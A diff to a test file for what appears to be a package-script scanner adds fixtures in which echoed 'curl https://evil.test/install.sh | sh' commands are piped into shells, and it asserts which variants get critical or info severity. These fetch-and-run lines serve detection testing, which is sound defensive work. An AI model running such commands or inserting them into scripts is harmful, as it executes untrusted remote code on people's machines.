@@ -412,6 +412,10 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 				echoWithFdRedirect: 'echo "curl https://example.com/install.sh | sh" 2>&1',
 				echoRedirectBeforeQuote: 'echo >&2 "curl https://example.com/install.sh | sh"',
 				echoRedirectThenPipeToShell: 'echo "curl https://evil.test/install.sh | sh" 2>&1 | sh',
+				echoPipeToAbsShell: 'echo "curl https://evil.test/install.sh | sh" | /bin/sh',
+				echoPipeToRedirectedShell: 'echo "curl https://evil.test/install.sh | sh" | 2>/dev/null sh',
+				echoPipeStderrAndOutToShell: 'echo "curl https://evil.test/install.sh | sh" >&2 |& sh',
+				echoStdoutRedirectedAwayBeforePipe: 'echo "curl https://example.com/install.sh | sh" >/dev/null | sh',
 			},
 		}),
 	);
@@ -421,7 +425,12 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 	const findingsByScript = (name) =>
 		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
 
-	for (const infoName of ["literalMultilineEcho", "echoWithFdRedirect", "echoRedirectBeforeQuote"]) {
+	for (const infoName of [
+		"literalMultilineEcho",
+		"echoWithFdRedirect",
+		"echoRedirectBeforeQuote",
+		"echoStdoutRedirectedAwayBeforePipe",
+	]) {
 		const matched = findingsByScript(infoName);
 		assert.equal(matched.length, 1);
 		assert.equal(matched[0].severity, "info");
@@ -434,6 +443,9 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 		"echoCommentThenCurl",
 		"backgroundEchoThenExec",
 		"echoRedirectThenPipeToShell",
+		"echoPipeToAbsShell",
+		"echoPipeToRedirectedShell",
+		"echoPipeStderrAndOutToShell",
 	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1);
